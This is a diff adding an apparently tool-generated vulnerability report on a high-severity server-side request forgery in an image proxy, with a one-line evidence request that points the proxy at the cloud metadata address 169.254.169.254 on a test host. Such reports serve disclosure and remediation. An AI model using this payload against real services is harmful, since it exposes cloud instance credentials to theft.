@@ -1,0 +1,35 @@
+# [HIGH] SSRF in image proxy
+
+- **Class**: ssrf
+- **Severity**: high
+- **Status**: in_progress
+- **Found at**: 2025-12-31 23:59:58
+- **Generated at**: 2026-03-04 05:06:07
+
+## Summary
+
+The proxy fetches arbitrary URLs.
+
+## Evidence
+
+```
+GET /img?url=http://169.254.169.254/ HTTP/1.1
+```
+
+## Detailed Report
+
+## Analysis
+
+Metadata endpoint reachable.
+
+## Related Traffic Evidence
+
+Evidence version: 2; bindings: 1.
+
+The evidence has changed; the detailed report needs updating.
+
+1. **Evidence #31 · exploit** — `GET https://example.test/img?url=http://169.254.169.254/`, status 200
+   response body
+   is not shown
+   [Request message](evidence/9/31/request.http) · [Response message](evidence/9/31/response.http)
+
